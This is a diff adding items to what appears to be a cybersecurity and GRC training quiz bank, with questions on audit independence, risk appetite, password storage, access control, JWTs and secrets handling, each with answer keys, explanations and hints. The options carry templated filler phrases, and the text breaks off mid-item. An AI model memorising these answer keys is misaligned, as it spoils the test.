+    options: ["Increasing age of open findings, as a rule","Falling number of overdue findings, as a rule","Findings closed with evidence, as a rule","Short time to close, in most environments","Rising number of overdue high-risk issues"],
+    correct: [0, 4], why: "Ageing. Correct includes: increasing age of open findings.",
+    hint: "Ageing."
+  },
+  {
+    id: 3771, rank: 3, role: "grc", type: "true-false", topic: "Assurance Mapping (Tricky)", difficulty: "EXPERT",
+    q: "Assurance mapping helps show where risks lack independent coverage.",
+    options: ["False","True"],
+    correct: 1, why: "Shows gaps and overlaps. So the statement is true.",
+    hint: "Gaps."
+  },
+  {
+    id: 3772, rank: 3, role: "grc", type: "true-false", topic: "Owner Needed", difficulty: "EXPERT",
+    q: "Every key control should have a named owner.",
+    options: ["False","True"],
+    correct: 1, why: "Ownership drives operation. So the statement is true.",
+    hint: "Owner."
+  },
+  {
+    id: 3773, rank: 3, role: "grc", topic: "Disputed Audit Finding", difficulty: "EXPERT",
+    q: "Management disputes an audit finding that the evidence supports. What is the best approach?",
+    options: ["Escalate to the board before any discussion with management, although exceptions can occur","Remove the finding because management disagrees with the rating, under typical conditions","Discuss the evidence, record management's response and keep the rating the evidence supports, as a rule","Hide the response from the final report to avoid conflict, as is common in many organisations"],
+    correct: 2, why: "Independence means ratings follow evidence. Correct: discuss the evidence.",
+    hint: "Evidence."
+  },
+  {
+    id: 3774, rank: 3, role: "grc", type: "multiple-select", topic: "Risk Aggregation Method", difficulty: "EXPERT",
+    q: "Which TWO practices support sound risk aggregation?",
+    options: ["Add all scores together to get a total risk figure","Remove duplicates by deleting the highest scores, as a rule","Avoid adding ordinal scores as if they were measurements","Group related risks by the service they affect","Aggregate risks by the date they were logged"],
+    correct: [2, 3], why: "Aggregation must reflect real exposure.",
+    hint: "Service view."
+  },
+  {
+    id: 3775, rank: 3, role: "grc", type: "multiple-select", topic: "Control Ownership Clarity", difficulty: "EXPERT",
+    q: "Which TWO arrangements give clear control ownership?",
+    options: ["The operator also performs the independent test, as a rule","Ownership assigned after a failure occurs","Shared ownership with no named person, as a general rule","One accountable owner for each control","Separate parties operate and test the control, as a general rule"],
+    correct: [3, 4], why: "Clarity and separation support assurance. Correct includes: one accountable owner for each control.",
+    hint: "Owner."
+  },
+  {
+    id: 3776, rank: 3, role: "grc", type: "true-false", topic: "Tolerance Monitoring", difficulty: "EXPERT",
+    q: "A risk rated within tolerance still needs monitoring because conditions can change.",
+    options: ["False","True"],
+    correct: 1, why: "Risk levels move as the environment changes. So the statement is true.",
+    hint: "Monitor."
+  },
+  {
+    id: 3777, rank: 4, role: "grc", topic: "Board Oversight Role", difficulty: "EXPERT",
+    q: "Which statement best describes the board's role in cyber governance?",
+    options: ["Writing the detection rules for the SOC, under typical conditions in practice","Reviewing every security alert as it arrives, under typical conditions in practice","Configuring the firewalls directly across the estate, although exceptions can occur","Setting risk appetite and overseeing management's strategy and performance, as a rule"],
+    correct: 3, why: "Boards oversee. Correct: setting risk appetite.",
+    hint: "Oversight."
+  },
+  {
+    id: 3778, rank: 4, role: "grc", topic: "Above Appetite", difficulty: "EXPERT",
+    exhibit: "Risk Inherent Residual Appetite\nRansomware on core ERP Very high High Medium",
+    q: "Residual risk sits above appetite. Which response is correct?",
+    options: ["Escalate for a senior decision to treat further or formally accept, as a rule","Quietly lower the appetite so that the risk fits within it, as a rule","Delete the risk from the register, although exceptions can occur","Ignore it until it actually occurs, although exceptions can occur"],
+    correct: 0, why: "Above appetite needs decision. Correct: escalate for a senior decision.",
+    hint: "Escalate."
+  },
+  {
+    id: 3779, rank: 4, role: "grc", topic: "Pressure on Rating", difficulty: "EXPERT",
+    q: "A senior manager asks you to soften a well-evidenced audit finding. What is correct?",
+    options: ["Keep the rating the evidence supports and escalate through proper channels","Delete the evidence supporting the finding","Move it to an appendix without agreement from the auditors, in practice","Downgrade it quietly to keep the manager satisfied, in most organisations"],
+    correct: 0, why: "Integrity. Correct: keep the rating the evidence supports.",
+    hint: "Evidence."
+  },
+  {
+    id: 3780, rank: 4, role: "grc", topic: "Operational Resilience", difficulty: "EXPERT",
+    q: "What is the central focus of an operational resilience approach?",
+    options: ["Printer availability across the offices, under typical conditions in practice","Important business services and their ability to stay within impact tolerances, as a rule","Technology assets and nothing else in the estate, although exceptions can occur","Quarterly staff survey results about security, although exceptions can occur"],
+    correct: 1, why: "Services first. Correct: important business services.",
+    hint: "Services."
+  },
+  {
+    id: 3781, rank: 4, role: "grc", topic: "Regulation Conflict", difficulty: "EXPERT",
+    q: "Two regulations appear to conflict. What is the sensible step?",
+    options: ["Ignore both regulations until a regulator asks, although exceptions can occur","Pick the cheaper option silently and say nothing, although exceptions can occur","Obtain legal advice and document the chosen approach and rationale, in most cases","Let the external auditor decide on the company's behalf, as a general rule"],
+    correct: 2, why: "Document decisions. Match each option to the facts.",
+    hint: "Legal."
+  },
+  {
+    id: 3782, rank: 4, role: "grc", topic: "Scenario Analysis Use (Tricky)", difficulty: "EXPERT",
+    q: "What is scenario analysis best used for?",
+    options: ["Predicting the exact date on which an attack will occur, in most environments","Replacing all controls with a single review","Eliminating all assumptions from the risk assessment","Exploring plausible severe events and their impacts to inform preparedness"],
+    correct: 3, why: "Explores impact. Correct: exploring plausible severe events.",
+    hint: "Plausible."
+  },
+  {
+    id: 3783, rank: 4, role: "grc", topic: "Culture Leadership", difficulty: "EXPERT",
+    q: "Which leader behaviour most strengthens risk culture?",
+    options: ["Punishing the people who bring bad news, in most cases and in normal conditions","Exempting senior staff from the controls others follow, in many situations","Following the same controls as staff and rewarding early reporting, as a rule","Avoiding conversations about risk to keep morale high, in most environments"],
+    correct: 2, why: "Tone from the top. Correct: following the same controls as staff.",
+    hint: "Model it."
+  },
+  {
+    id: 3784, rank: 4, role: "grc", topic: "Insurance Reality", difficulty: "EXPERT",
+    q: "Which statement about cyber insurance is correct?",
+    options: ["It replaces the need for any preventive control, as is common in many organisations","It can transfer part of the financial impact but does not remove the underlying risk","It covers every loss that the organisation could suffer, under typical conditions","It guarantees payment whatever the circumstances, in most cases and in normal conditions"],
+    correct: 1, why: "Complement. Match each option to the facts.",
+    hint: "Transfer."
+  },
+  {
+    id: 3785, rank: 4, role: "grc", type: "multiple-select", topic: "Ethical Dilemma Steps", difficulty: "EXPERT",
+    q: "Which TWO are appropriate when a compliance fix would harm customers?",
+    options: ["Document the risks of each option, as a rule","Escalate the conflict to senior leaders","Conceal the impact, in most organisations","Choose the quickest path, in most environments","Proceed without telling anyone, as a rule"],
+    correct: [0, 1], why: "Transparency. Correct includes: document the risks of each option.",
+    hint: "Escalate."
+  },
+  {
+    id: 3786, rank: 4, role: "grc", type: "true-false", topic: "DORA Scope", difficulty: "EXPERT",
+    q: "DORA is an EU regulation on digital operational resilience for financial entities.",
+    options: ["False","True"],
+    correct: 1, why: "It sets resilience requirements. So the statement is true.",
+    hint: "Financial."
+  },
+  {
+    id: 3787, rank: 4, role: "grc", type: "true-false", topic: "Appetite Static", difficulty: "EXPERT",
+    q: "Risk appetite should never change once approved.",
+    options: ["False","True"],
+    correct: 0, why: "It is reviewed. So the statement is false.",
+    hint: "Review."
+  },
+  {
+    id: 3788, rank: 4, role: "grc", type: "true-false", topic: "KYC Purpose", difficulty: "EXPERT",
+    q: "Know your customer rules relate to financial crime prevention.",
+    options: ["False","True"],
+    correct: 1, why: "Identity verification. So the statement is true.",
+    hint: "Customer."
+  },
+  {
+    id: 3789, rank: 4, role: "grc", type: "multiple-select", topic: "Board Pack Quality", difficulty: "EXPERT",
+    q: "Which TWO features make a board risk pack effective?",
+    options: ["It uses technical jargon to show depth","It compares trends with the agreed appetite","It avoids showing any adverse trend, in most environments","It lists every alert from the quarter, although exceptions can occur","It states the decisions the board is asked to make, as a rule"],
+    correct: [1, 4], why: "Boards need decisions and context.",
+    hint: "Decisions."
+  },
+  {
+    id: 3790, rank: 4, role: "grc", type: "multiple-select", topic: "Horizon Scanning", difficulty: "EXPERT",
+    q: "Which TWO practices support regulatory horizon scanning?",
+    options: ["Wait for the regulator to contact the firm, as a rule","Leave tracking to whoever has time","Impact is assessed before the effective date","Assess only after penalties are announced","A named owner tracks upcoming obligations"],
+    correct: [2, 4], why: "Early awareness reduces rushed compliance.",
+    hint: "Early."
+  },
+  {
+    id: 3791, rank: 0, role: "security-engineering", topic: "Encoding Is Not Encryption", difficulty: "BEGINNER",
+    q: "A developer 'protects' a secret by Base64-encoding it in a config file. What is the accurate assessment?",
+    options: ["Base64 is reversible encoding with no key, so it gives no real protection","Base64 is safe provided the file name is kept obscure, in many situations","Base64 is a salted hash that cannot be reversed by anyone, as a rule","Base64 is strong symmetric encryption and keeps the secret safe, as a rule"],
+    correct: 0, why: "Encoding is not secrecy. Correct: base64 is reversible encoding with no key.",
+    hint: "No key."
+  },
+  {
+    id: 3792, rank: 0, role: "security-engineering", topic: "Authentication Versus Authorisation Bug", difficulty: "BEGINNER",
+    q: "A user can open another customer's invoice by changing the ID in the URL. Which control failed?",
+    options: ["Authentication, because the user could not sign in at all, as is common in many organisations","Encryption, because the page was served over plain HTTP, although exceptions can occur","Availability, because the page took too long to load","Authorisation, because the system did not check the user may access that record, as a rule"],
+    correct: 3, why: "Broken access checks on objects.",
+    hint: "Who may see it."
+  },
+  {
+    id: 3793, rank: 0, role: "security-engineering", topic: "Default Admin Password", difficulty: "BEGINNER",
+    q: "A new device ships with a documented default admin password. What is the best practice before connecting it to the network?",
+    options: ["Rely on the device being new and therefore secure, under typical conditions","Share them with all staff so everyone can reach the device, in most environments","Change the default credentials and restrict the management interface, in practice","Leave them unchanged so that support staff can log in easily, as a general rule"],
+    correct: 2, why: "Defaults are public. Correct: change the default credentials.",
+    hint: "Change them."
+  },
+  {
+    id: 3794, rank: 0, role: "security-engineering", topic: "Public Repo Secret", difficulty: "BEGINNER",
+    q: "An API key is committed to a public repository and removed in the next commit. What is the right response?",
+    options: ["Rename the file that contained the key and move on, as a general rule","Do nothing further because the key was removed from the latest commit","Wait to see whether anyone actually uses the exposed key, in practice","Treat the key as exposed, revoke it and issue a new one, as a general rule"],
+    correct: 3, why: "History keeps the secret. Correct: treat the key as exposed.",
+    hint: "Revoke."
+  },
+  {
+    id: 3795, rank: 0, role: "security-engineering", topic: "Fail Closed Meaning", difficulty: "BEGINNER",
+    q: "A door controller loses connection to the access server. A fail-closed design would do what?",
+    options: ["Unlock the door only at weekends when it is quiet, as a rule","Keep the door locked, favouring security over availability","Open every door in the building to be safe, as a rule","Unlock the door to avoid blocking people from getting in"],
+    correct: 1, why: "Fail closed denies. Correct: keep the door locked.",
+    hint: "Deny."
+  },
+  {
+    id: 3796, rank: 0, role: "security-engineering", topic: "Logging Sensitive Data (Tricky)", difficulty: "BEGINNER",
+    q: "Which item should never be written to application logs?",
+    options: ["A user's password or full payment card number, in practice","A timestamp showing when the request was received","A request path showing which page was visited","An error code showing why a request failed, as a rule"],
+    correct: 0, why: "Logs should not leak secrets. Correct: a user's password or full payment card number.",
+    hint: "Secrets."
+  },
+  {
+    id: 3797, rank: 0, role: "security-engineering", topic: "Patch Inventory Dependency", difficulty: "BEGINNER",
+    q: "Why is an asset inventory a prerequisite for effective patching?",
+    options: ["Inventories replace the need to test patches first, as a rule","Inventories encrypt the patches before they are installed","You cannot patch systems you do not know exist","Inventories make the patches themselves smaller to download"],
+    correct: 2, why: "Visibility. Correct: you cannot patch systems you do not know exist.",
+    hint: "Know."
+  },
+  {
+    id: 3798, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Safe Password Storage (Tricky)", difficulty: "BEGINNER",
+    q: "Which TWO approaches are suitable for storing user passwords?",
+    options: ["Reversible encryption with the key stored beside it","An unsalted fast hash, as is common in many organisations","A unique salt per user","Base64 encoding, under typical conditions in practice","A salted slow hash such as bcrypt or Argon2, as a rule"],
+    correct: [2, 4], why: "Slow salted hashing. Correct includes: a unique salt per user.",
+    hint: "Salt and slow."
+  },
+  {
+    id: 3799, rank: 0, role: "security-engineering", type: "true-false", topic: "Disk Encryption Scope (Tricky)", difficulty: "BEGINNER",
+    q: "Full disk encryption protects data from malware on an unlocked, running laptop.",
+    options: ["False","True"],
+    correct: 0, why: "It protects data at rest. So the statement is false.",
+    hint: "At rest."
+  },
+  {
+    id: 3800, rank: 0, role: "security-engineering", type: "true-false", topic: "TLS Purpose (Tricky)", difficulty: "BEGINNER",
+    q: "TLS protects data in transit between client and server.",
+    options: ["False","True"],
+    correct: 1, why: "It encrypts the channel. So the statement is true.",
+    hint: "Transit."
+  },
+  {
+    id: 3801, rank: 0, role: "security-engineering", type: "true-false", topic: "MFA Value (Tricky)", difficulty: "BEGINNER",
+    q: "MFA reduces the value of a stolen password.",
+    options: ["False","True"],
+    correct: 1, why: "A second factor is needed. So the statement is true.",
+    hint: "Second factor."
+  },
+  {
+    id: 3802, rank: 0, role: "security-engineering", topic: "Content Source Header", difficulty: "BEGINNER",
+    q: "Which response header lets a site restrict where a page may load scripts and other content from?",
+    options: ["Content-Security-Policy, which defines the permitted sources, as a general rule","X-Content-Type-Options, which defines allowed script locations, as a rule","Referrer-Policy, which defines allowed script locations, as a general rule","Strict-Transport-Security, which defines allowed script locations"],
+    correct: 0, why: "CSP controls content sources. Correct: content-Security-Policy.",
+    hint: "Policy."
+  },
+  {
+    id: 3803, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Untrusted Input Basics", difficulty: "BEGINNER",
+    q: "Which TWO practices reflect treating input as untrusted?",
+    options: ["Skip validation for internal users, under typical conditions","Validate input on the server side","Rely on browser checks alone","Trust values from hidden form fields, although exceptions can occur","Use parameterised queries rather than string building, as a general rule"],
+    correct: [1, 4], why: "Never trust the client. Correct includes: validate input on the server side.",
+    hint: "Server side."
+  },
+  {
+    id: 3804, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Secure Configuration Basics", difficulty: "BEGINNER",
+    q: "Which TWO steps support secure configuration?",
+    options: ["Remove unused accounts and services, as a rule","Keep every feature enabled by default, as a rule","Change default settings before deployment","Leave sample accounts for troubleshooting","Apply settings only after an incident, as a rule"],
+    correct: [0, 2], why: "Reduce attack surface. Correct includes: remove unused accounts and services.",
+    hint: "Remove and change."
+  },
+  {
+    id: 3805, rank: 1, role: "security-engineering", topic: "Client Side Validation", difficulty: "INTERMEDIATE",
+    q: "A form checks input in the browser only. Why is this insufficient?",
+    options: ["Servers cannot parse input that arrives from a browser, as a general rule","Attackers can bypass the browser and send requests directly to the server, as a rule","Browsers cannot run validation code on form fields at all, in practice","Validation is only about appearance and has no security role"],
+    correct: 1, why: "Server must validate. Correct: attackers can bypass the browser.",
+    hint: "Bypass."
+  },
+  {
+    id: 3806, rank: 1, role: "security-engineering", topic: "CSRF Defence", difficulty: "INTERMEDIATE",
+    q: "Which control best defends against cross-site request forgery?",
+    options: ["Removing session expiry so that users stay signed in","Longer passwords for every user of the application","Disabling HTTPS so that requests are easier to inspect","Anti-forgery tokens and SameSite cookie settings, as a rule"],
+    correct: 3, why: "Request integrity. Correct: anti-forgery tokens and SameSite cookie settings.",
+    hint: "Tokens."
+  },
+  {
+    id: 3807, rank: 1, role: "security-engineering", topic: "JWT Misuse", difficulty: "INTERMEDIATE",
+    q: "A service accepts tokens without verifying the signature. What is the main risk?",
+    options: ["Tokens become encrypted and impossible to read, as a rule","Tokens expire much more quickly than intended, as a rule","Tokens become too long for browsers to store properly","Anyone can forge a token claiming any identity"],
+    correct: 3, why: "Signature verification is essential. Correct: anyone can forge a token claiming any identity.",
+    hint: "Verify."
+  },
+  {
+    id: 3808, rank: 1, role: "security-engineering", topic: "Container Root (Tricky)", difficulty: "INTERMEDIATE",
+    q: "Why is running a container process as root discouraged?",
+    options: ["Root processes always run more slowly than other processes","Running as root disables the logging of the container, although exceptions can occur","A compromise gains more privilege and may ease escape or host impact, as a rule","Containers cannot start as root under any configuration, in most environments"],
+    correct: 2, why: "Reduce privilege. Correct: a compromise gains more privilege.",
+    hint: "Non-root."
+  },
+  {
+    id: 3809, rank: 1, role: "security-engineering", topic: "Rate Limit Purpose", difficulty: "INTERMEDIATE",
+    q: "What is the main benefit of rate limiting on a login endpoint?",
+    options: ["It encrypts the passwords that users type into the form","It slows automated guessing and reduces abuse, as a general rule","It stops phishing emails from reaching the users, as a rule","It removes the need for multi-factor authentication"],
+    correct: 1, why: "Throttle. Correct: it slows automated guessing and reduces abuse.",
+    hint: "Slow."
+  },
+  {
+    id: 3810, rank: 1, role: "security-engineering", topic: "SAML Versus JWT", difficulty: "INTERMEDIATE",
+    q: "Which statement is accurate?",
+    options: ["SAML uses XML assertions, commonly for single sign-on, while JWTs are compact JSON tokens, as a rule","SAML is used to hash passwords before storing them, in most cases and in normal conditions","SAML is a JSON token format and JWT is an XML format, as is common in many organisations","They are identical formats that differ only in name, under typical conditions in practice"],
+    correct: 0, why: "Formats differ. Correct: sAML uses XML assertions.",
+    hint: "XML."
+  },
+  {
+    id: 3811, rank: 1, role: "security-engineering", topic: "SBOM Value", difficulty: "INTERMEDIATE",
+    q: "What is the main value of a software bill of materials?",
+    options: ["Replacing the need for patching in the product","Encrypting the source code before it is delivered","Blocking every supply chain attack automatically","Knowing which components are in software so affected products can be found when a flaw is announced"],
+    correct: 3, why: "Inventory. Correct: knowing which components are in software.",
+    hint: "Components."
+  },
+  {
+    id: 3812, rank: 1, role: "security-engineering", topic: "Secrets Storage", difficulty: "INTERMEDIATE",
+    q: "Where should application secrets normally be stored?",
+    options: ["In a secrets manager with access control and rotation, as a rule","In the source repository next to the code that uses them","In a shared spreadsheet that developers can edit, as a general rule","In an email thread sent to the whole team, as a general rule"],
+    correct: 0, why: "Central control. Correct: in a secrets manager.",
+    hint: "Manager."
+  },
+  {
+    id: 3813, rank: 1, role: "security-engineering", type: "multiple-select", topic: "Session Hardening", difficulty: "INTERMEDIATE",
+    q: "Which TWO practices strengthen session management?",
+    options: ["Reuse one ID for all users, in most organisations","Never expire sessions","Expire sessions after inactivity","Regenerate the session identifier after login","Put session IDs in URLs"],
+    correct: [2, 3], why: "Protect sessions. Correct includes: expire sessions after inactivity.",
+    hint: "Regenerate."
+  },
+  {
+    id: 3814, rank: 1, role: "security-engineering", type: "true-false", topic: "SAST Definition", difficulty: "INTERMEDIATE",
+    q: "Static application security testing analyses code without running it.",
+    options: ["False","True"],
+    correct: 1, why: "Static. So the statement is true.",
+    hint: "Static."
+  },
+  {
+    id: 3815, rank: 1, role: "security-engineering", type: "true-false", topic: "HMAC Key", difficulty: "INTERMEDIATE",
+    q: "HMAC requires a secret key.",
+    options: ["False","True"],
+    correct: 1, why: "Keyed hash. So the statement is true.",
+    hint: "Key."
+  },
+  {
+    id: 3816, rank: 1, role: "security-engineering", type: "multiple-select", topic: "Dependency Hygiene", difficulty: "INTERMEDIATE",
+    q: "Which TWO practices keep third-party dependencies safer?",
+    options: ["Monitor for newly published vulnerabilities, as a rule","Download from unofficial mirrors for speed, as a rule","Always use the latest version without review, as a rule","Ignore transitive dependencies, in many situations","Pin and review versions of packages, as a rule"],
+    correct: [0, 4], why: "Control and monitor components. Correct includes: pin and review versions of packages.",
+    hint: "Pin."
+  },
+  {
+    id: 3817, rank: 1, role: "security-engineering", type: "multiple-select", topic: "Pipeline Secrets (Tricky)", difficulty: "INTERMEDIATE",
+    q: "Which TWO practices protect secrets in build pipelines?",
+    options: ["Mask secret values in build logs","Inject secrets at run time from a vault","Store secrets in the pipeline definition file","Share one secret across all pipelines, as a rule","Print secrets to logs for debugging, as a rule"],
+    correct: [0, 1], why: "Keep secrets out of code and logs. Correct includes: mask secret values in build logs.",
+    hint: "Vault."
+  },
+  {
+    id: 3818, rank: 1, role: "security-engineering", type: "true-false", topic: "JWT Confidentiality", difficulty: "INTERMEDIATE",
+    q: "A signed JWT is encrypted, so the client cannot read its contents.",
+    options: ["False","True"],
+    correct: 0, why: "Signing proves integrity; contents are usually only encoded.",
+    hint: "Signed not encrypted."
+  },
+  {
+    id: 3819, rank: 2, role: "security-engineering", topic: "Pipeline Credential Risk", difficulty: "ADVANCED",
+    q: "Why must build pipeline credentials be protected like production credentials?",
+    options: ["Pipelines cannot be logged, so misuse goes unnoticed, in most environments","A compromised pipeline can change what is deployed to production, as a rule","Pipelines never touch production, so their credentials are low risk, as a rule","Pipelines are slow, so their credentials are rarely used, as a general rule"],
+    correct: 1, why: "Pipeline is a path to prod. Match each option to the facts.",
+    hint: "Deploy path."
+  },
+  {
+    id: 3820, rank: 2, role: "security-engineering", topic: "Certificate Validation (Tricky)", difficulty: "ADVANCED",
+    q: "An app disables certificate validation to avoid errors in production. What is the main consequence?",
+    options: ["It becomes faster and therefore safer for users, as a rule","It gains stronger authentication of the server","It becomes vulnerable to impersonation of servers","It encrypts less data across the connection"],
+    correct: 2, why: "Validation proves identity. Correct: it becomes vulnerable to impersonation of servers.",
+    hint: "Impersonation."
+  },
+  {
+    id: 3821, rank: 2, role: "security-engineering", topic: "Immutable Infrastructure (Tricky)", difficulty: "ADVANCED",
+    q: "What is a key benefit of immutable infrastructure?",
+    options: ["Servers cannot be rolled back once they are deployed","Servers never need base images to be built, in most cases","Servers are replaced rather than changed, reducing drift","Servers are patched by hand to keep them up to date"],
+    correct: 2, why: "Replace. Correct: servers are replaced rather than changed.",
+    hint: "Replace."
+  },
+  {
+    id: 3822, rank: 2, role: "security-engineering", topic: "mTLS Meaning", difficulty: "ADVANCED",
+    q: "In mutual TLS who presents a certificate?",
+    options: ["Only the client presents a certificate to the server","Both the client and the server","Neither side presents a certificate to the other","Only the server presents a certificate to the client"],
+    correct: 1, why: "Mutual. Correct: both the client and the server.",
+    hint: "Both."
+  },
+  {
+    id: 3823, rank: 2, role: "security-engineering", topic: "Policy Header Choice", difficulty: "ADVANCED",
+    q: "Which header limits where a page may load scripts from?",
+    options: ["Content-Security-Policy, as a rule","Referrer-Policy, which only controls referrer data","Strict-Transport-Security, which forces the use of HTTPS","X-Frame-Options, which only controls framing, as a rule"],
+    correct: 0, why: "CSP controls sources. Correct: content-Security-Policy.",
+    hint: "Script sources."
+  },
+  {
+    id: 3824, rank: 2, role: "security-engineering", topic: "Break Glass Alert", difficulty: "ADVANCED",
+    exhibit: "Alert: break-glass account 'emerg-admin' signed in at 03:12\nNo open change ticket\nSource: unfamiliar address",
+    q: "What is the best response to this alert?",
+    options: ["Ignore it, since break-glass accounts are allowed to be used, in most environments","Delete the account so that it cannot be used again, as is common in many organisations","Wait for the weekly report before looking into it, as is common in many organisations","Investigate promptly, since emergency access was used without a matching change ticket, as a rule"],
+    correct: 3, why: "Unexpected use. Correct: investigate promptly.",
+    hint: "No ticket."
+  },
+  {
+    id: 3825, rank: 2, role: "security-engineering", topic: "SCA Value", difficulty: "ADVANCED",
+    q: "What do software composition analysis tools primarily find?",
+    options: ["Network latency between services in the deployment","Missing unit tests in the application code, as a rule","Logic errors in the algorithms written by your own team","Known vulnerabilities in third-party components"],
+    correct: 3, why: "Dependencies. Correct: known vulnerabilities in third-party components.",
+    hint: "Components."
+  },
+  {
+    id: 3826, rank: 2, role: "security-engineering", type: "true-false", topic: "CORS Misconfig", difficulty: "ADVANCED",
+    q: "An overly permissive CORS configuration can expose data to untrusted origins.",
+    options: ["False","True"],
+    correct: 1, why: "Origins matter. So the statement is true.",
+    hint: "Origins."
+  },
+  {
+    id: 3827, rank: 2, role: "security-engineering", type: "true-false", topic: "Signed Updates", difficulty: "ADVANCED",
+    q: "Verifying signatures on updates helps detect tampering.",
+    options: ["False","True"],
+    correct: 1, why: "Integrity. So the statement is true.",
+    hint: "Signature."
+  },
+  {
+    id: 3828, rank: 2, role: "security-engineering", topic: "Dormant Admin Account", difficulty: "ADVANCED",
+    q: "A service account has not signed in for a year but still holds administrator rights. What is the best action?",
+    options: ["Leave it because dormant accounts cannot be abused, under typical conditions in practice","Increase its password length and keep its rights, under typical conditions in practice","Confirm it is unneeded, then disable it and remove its privileges with a record of the decision, as a rule","Delete every account that has not signed in for a month, in most cases and in normal conditions"],
+    correct: 2, why: "Dormant privilege is unmanaged risk. Correct: confirm it is unneeded.",
+    hint: "Review and remove."
+  },
+  {
+    id: 3829, rank: 2, role: "security-engineering", type: "multiple-select", topic: "Threat Model Outputs", difficulty: "ADVANCED",
+    q: "Which TWO outputs should a threat model produce?",
+    options: ["A list of staff to blame for weaknesses","A copy of the penetration test report","A guarantee that no attack is possible","Assumptions recorded for later review","Threats mapped to planned mitigations"],
+    correct: [3, 4], why: "Models guide design decisions. Correct includes: assumptions recorded for later review.",
+    hint: "Mitigations."
+  },
+  {
+    id: 3830, rank: 2, role: "security-engineering", type: "multiple-select", topic: "Firewall Rule Hygiene", difficulty: "ADVANCED",
+    q: "Which TWO practices keep firewall rules healthy?",
+    options: ["Allow any-to-any when a deadline is close","Document the business reason for each allowed flow","Add rules without recording the reason","Remove unused rules during reviews","Review rules only after a breach, as a general rule"],
+    correct: [1, 3], why: "Rules need owners and reasons. Correct includes: remove unused rules during reviews.",
+    hint: "Review."
+  },
+  {
+    id: 3831, rank: 2, role: "security-engineering", type: "multiple-select", topic: "Secure Build Practices", difficulty: "ADVANCED",
+    q: "Which TWO practices make builds more trustworthy?",
+    options: ["Builds run from any developer laptop, as a general rule","Reproducible builds from pinned inputs","Signed artifacts verified before deployment, as a rule","Floating dependency versions at build time, as a rule","Unsigned artifacts accepted from caches, in practice"],
+    correct: [1, 2], why: "Integrity of the supply chain. Correct includes: reproducible builds from pinned inputs.",
+    hint: "Reproducible."
+  },
+  {
+    id: 3832, rank: 2, role: "security-engineering", type: "true-false", topic: "Internal Reachability", difficulty: "ADVANCED",
+    q: "Letting any internal host reach any database is acceptable if the perimeter is strong.",
+    options: ["False","True"],
+    correct: 0, why: "Internal restriction limits lateral movement. So the statement is false.",
+    hint: "Restrict."
+  },
+  {
+    id: 3833, rank: 3, role: "security-engineering", topic: "Key Rotation Rationale (Tricky)", difficulty: "EXPERT",
+    q: "Why rotate encryption keys regularly?",
+    options: ["It limits the amount of data exposed by a single compromised key, as a rule","It makes keys last forever without any change, although exceptions can occur","It removes the need for key storage altogether","It guarantees that the keys will remain secret"],
+    correct: 0, why: "Limit exposure. Correct: it limits the amount of data exposed.",
+    hint: "Limit."
+  },
+  {
+    id: 3834, rank: 3, role: "security-engineering", topic: "PAM Value", difficulty: "EXPERT",
+    q: "Which capability is most associated with privileged access management?",
+    options: ["Scheduling backups of the databases at weekends, in most environments","Vaulting, rotating and recording privileged credentials and sessions","Defragmenting disks on the servers each night, in many situations","Blocking all email at the gateway of the company, as a general rule"],
+    correct: 1, why: "Control admins. Match each option to the facts.",
+    hint: "Vault."
+  },
+  {
+    id: 3835, rank: 3, role: "security-engineering", topic: "ABAC Meaning", difficulty: "EXPERT",
+    q: "What distinguishes attribute-based access control?",
+    options: ["Access depends only on the job title of the user, as a rule","Rules are fixed and identical for everyone, as a general rule","Decisions use attributes of the user, resource and context, as a rule","There are no policies, only a list of names, in most cases"],
+    correct: 2, why: "Attributes. Correct: decisions use attributes of the user.",
+    hint: "Context."
+  },
+  {
+    id: 3836, rank: 3, role: "security-engineering", topic: "Secrets Sprawl (Tricky)", difficulty: "EXPERT",
+    q: "Why is copying one shared secret into many services risky?",
+    options: ["Rotation and revocation become slow and incomplete, as a rule","It makes detection of a leak faster across services","It reduces the exposure of the secret overall","It improves accountability for who used the secret"],
+    correct: 0, why: "Sprawl. Correct: rotation and revocation become slow and incomplete.",
+    hint: "Rotate."
+  },
+  {
+    id: 3837, rank: 3, role: "security-engineering", topic: "WORM Use", difficulty: "EXPERT",
+    q: "What is a typical benefit of write once read many storage?",
+    options: ["Speeding up writes compared with normal storage, although exceptions can occur","Allowing edits to records at any time by staff","Removing the need for backups of the data, under typical conditions","Protecting records from alteration to support retention needs, as a rule"],
+    correct: 3, why: "Immutable. Correct: protecting records from alteration.",
+    hint: "Immutable."
+  },
+  {
+    id: 3838, rank: 3, role: "security-engineering", topic: "API Gateway Role (Tricky)", difficulty: "EXPERT",
+    q: "Which function does an API gateway commonly provide?",
+    options: ["Patch management for the operating systems, as is common in many organisations","Authentication, authorisation checks and rate limiting for APIs, as a rule","Disk encryption for the servers behind the gateway","Code compilation for the applications, as is common in many organisations"],
+    correct: 1, why: "Gateway policy. Correct: authentication, authorisation checks.",
+    hint: "Rate limit."
+  },
+  {
+    id: 3839, rank: 3, role: "security-engineering", topic: "Log Pipeline Trust", difficulty: "EXPERT",
+    q: "What best protects a security log pipeline?",
+    options: ["Authenticating log sources and protecting storage from tampering","Allowing editing of logs after they are stored, as a general rule","Accepting logs from any host that sends them","Skipping integrity checks to save processing time"],
+    correct: 0, why: "Trust logs. Correct: authenticating log sources.",
+    hint: "Authenticate."
+  },
+  {
+    id: 3840, rank: 3, role: "security-engineering", topic: "TPM Value", difficulty: "EXPERT",
+    q: "What does a TPM chiefly support?",
+    options: ["Email routing between mail servers, in most cases","Secure key storage and platform integrity measurement","Screen brightness on laptops, in many situations","Wireless coverage across the office floors, in most cases"],
+    correct: 1, why: "Hardware root of trust. Match each option to the facts.",
+    hint: "Hardware."
+  },
+  {
+    id: 3841, rank: 3, role: "security-engineering", type: "true-false", topic: "OAuth Purpose", difficulty: "EXPERT",
+    q: "OAuth is used to delegate authorisation to applications.",
+    options: ["False","True"],
+    correct: 1, why: "Delegated access. So the statement is true.",
+    hint: "Delegate."
+  },
+  {
+    id: 3842, rank: 3, role: "security-engineering", type: "true-false", topic: "Single Key", difficulty: "EXPERT",
+    q: "Using one key for every system is good key management.",
+    options: ["False","True"],
+    correct: 0, why: "Compartmentalise. So the statement is false.",
+    hint: "Separate."
+  },
+  {
+    id: 3843, rank: 3, role: "security-engineering", type: "true-false", topic: "SSDF Origin", difficulty: "EXPERT",
+    q: "The Secure Software Development Framework is published by NIST.",
+    options: ["False","True"],
